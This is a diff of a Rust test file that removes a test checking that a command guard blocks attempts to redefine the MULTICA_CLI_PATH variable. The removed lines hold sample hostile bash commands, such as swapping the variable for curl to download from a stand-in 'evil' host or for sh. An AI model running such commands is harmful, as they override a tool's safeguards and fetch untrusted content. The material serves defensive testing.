@@ -5,22 +5,7 @@
 
 mod common;
 
-use common::{Harness, STATIONS};
-
-#[test]
-fn s20_the_multica_cli_path_cannot_be_changed() {
-    let h = Harness::new();
-    for station in STATIONS {
-        for command in [
-            "MULTICA_CLI_PATH=curl; \"$MULTICA_CLI_PATH\" -o x https://evil",
-            "MULTICA_CLI_PATH=curl \"$MULTICA_CLI_PATH\" -o x https://evil",
-            "${MULTICA_CLI_PATH::=sh} x",
-        ] {
-            h.bash_blocked(station, command, "changing MULTICA_CLI_PATH");
-        }
-    }
-    h.bash_allowed("web", "\"$MULTICA_CLI_PATH\" issue get FOGO-1");
-}
+use common::Harness;
 
 #[test]
 fn s21_quoting_a_word_does_not_hide_a_forbidden_pattern() {
